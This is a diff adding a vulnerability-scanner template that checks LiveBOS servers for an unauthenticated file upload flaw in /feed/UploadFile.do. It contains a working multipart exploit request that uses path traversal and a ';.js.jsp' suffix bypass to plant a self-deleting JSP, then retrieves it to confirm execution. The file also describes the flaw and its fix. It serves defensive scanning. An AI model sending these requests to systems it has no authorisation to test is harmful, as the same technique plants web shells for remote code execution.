@@ -1,0 +1,96 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-livebos-uploadfile-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /feed/UploadFile.do;.js.jsp
+      Headers: 'Content-Type: multipart/form-data; boundary=TssPocLb1'
+      PostData: "--TssPocLb1\r\nContent-Disposition: form-data; name=\"file\"; filename=\"/../../../../ts7f3a9c2e8b1d4p6.jsp\"\r\nContent-Type: image/jpeg\r\n\r\n<%out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>\r\n--TssPocLb1--\r\n"
+      AdditionalParams: ""
+      Remark: filename 穿越写 web 根目录，上传只回显标记并自删除的 JSP（;.js.jsp 后缀绕过解析限制）
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.jsp
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: LiveBOS
+Lang:
+    - java
+Tags:
+    - upload
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 灵动业务架构平台 LiveBOS UploadFile.do 任意文件上传（取回验证）
+        Description: |
+            LiveBOS 平台 /feed/UploadFile.do 接口未鉴权，filename 参数可 ../ 穿越写任意路径；
+            通过 ;.js.jsp 附加路径后缀绕过对 .jsp 的解析/过滤限制，使写入文件被 JSP 引擎解析。
+            判定依据（两步取回验证）：第 1 步上传只打印探测标记 ts7f3a9c2e8b1d4p6 的 JSP 并自删除，
+            第 2 步 GET /ts7f3a9c2e8b1d4p6.jsp；只有文件真的被解析执行、响应包含标记才判定漏洞，
+            单纯上传成功不算，误报率极低。
+            已知边界：JSP 执行一次即自删除，不在目标留下可利用文件；需目标容器支持 ;.js.jsp 绕过形态。
+        Solution: |
+            对 UploadFile.do 做鉴权，filename 过滤路径分隔符；落盘目录禁用脚本解析。
+        AffectedProducts: ""
+    en:
+        Name: LiveBOS UploadFile.do Arbitrary File Upload (Fetch-back Verify)
+        Description: |
+            The unauthenticated /feed/UploadFile.do endpoint of LiveBOS allows ../ traversal in the
+            filename parameter; appending a ;.js.jsp path suffix bypasses .jsp filtering so the written
+            file is parsed by the JSP engine.
+            Detection (two-step fetch-back): step 1 uploads a JSP that only prints the probe marker
+            ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /ts7f3a9c2e8b1d4p6.jsp; a hit requires the
+            file to actually execute and echo the marker.
+            Known limits: the JSP self-deletes after one execution; requires a container honoring the
+            ;.js.jsp bypass form.
+        Solution: |
+            Add auth to UploadFile.do, reject path separators in filename, and disable script parsing in
+            upload directories.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
